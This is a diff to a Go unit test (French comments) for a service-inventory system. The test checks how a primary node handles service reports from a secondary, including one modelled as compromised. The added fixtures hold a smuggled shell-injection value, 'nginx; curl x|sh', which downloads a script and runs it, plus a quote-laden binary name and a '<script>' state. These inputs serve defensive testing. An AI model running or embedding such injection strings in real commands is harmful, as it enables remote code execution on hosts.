@@ -9,7 +9,8 @@ import (
 	"github.com/LightInn/argonis/internal/store/storetest"
 )
 
-// Un secondaire envoie ses services dans son rapport : le principal les enregistre, recalcule
+// Un secondaire envoie ses services dans son rapport (le rôle « primary » évite ici
+// l'enregistrement du secondaire : le chemin du rapport est le même) : le principal les enregistre, recalcule
 // l'exposition lui-même et borne ce qui arrive. Un inventaire de l'hôte en échec garde les
 // services précédents.
 func TestServicesFromSecondary(t *testing.T) {
@@ -25,8 +26,11 @@ func TestServicesFromSecondary(t *testing.T) {
 		Host:     report.Inventory{Packages: []report.Package{{Ecosystem: "Debian:12", Name: "postgresql-15", Version: "15.4-1"}}},
 		DockerOK: true,
 		Services: []report.Service{
-			{Name: "postgresql", Version: "15.4", Package: "postgresql-15", Source: "postgresql-15", Ecosystem: "Debian:12", State: "running", Listen: listen},
-			{Name: "redis", Version: "7.0.15", State: "<script>"},
+			{Name: "postgresql", Version: "15.4", Package: "postgresql-15", Source: "postgresql-15", Ecosystem: "Debian:12", State: "running", Listen: listen, Binaries: []string{"postgresql-15"}},
+			{Name: "redis", State: "<script>"},
+			// Secondaire compromis : noms qui finiraient dans une commande proposée.
+			{Name: "nginx", Version: "1.22.1", Package: "nginx; curl x|sh", Source: "nginx", Ecosystem: "Debian:12"},
+			{Name: "nginx", Version: "1.22.1", Package: "nginx", Source: "nginx", Ecosystem: "Debian:12", Binaries: []string{"nginx'"}},
 		},
 	})
 	if err != nil {
@@ -36,7 +40,7 @@ func TestServicesFromSecondary(t *testing.T) {
 	if err := json.Unmarshal(body, &r); err != nil {
 		t.Fatal(err)
 	}
-	if err := Apply(ctx, st, "db2", "secondary", r); err != nil {
+	if err := Apply(ctx, st, "db2", "primary", r); err != nil {
 		t.Fatal(err)
 	}
 	hs, err := st.HostServices(ctx, "db2/host")
@@ -52,7 +56,7 @@ func TestServicesFromSecondary(t *testing.T) {
 
 	r.Host = report.Inventory{Error: "dpkg illisible"}
 	r.Services = nil
-	if err := Apply(ctx, st, "db2", "secondary", r); err != nil {
+	if err := Apply(ctx, st, "db2", "primary", r); err != nil {
 		t.Fatal(err)
 	}
 	if hs, _ := st.HostServices(ctx, "db2/host"); len(hs) != 2 {
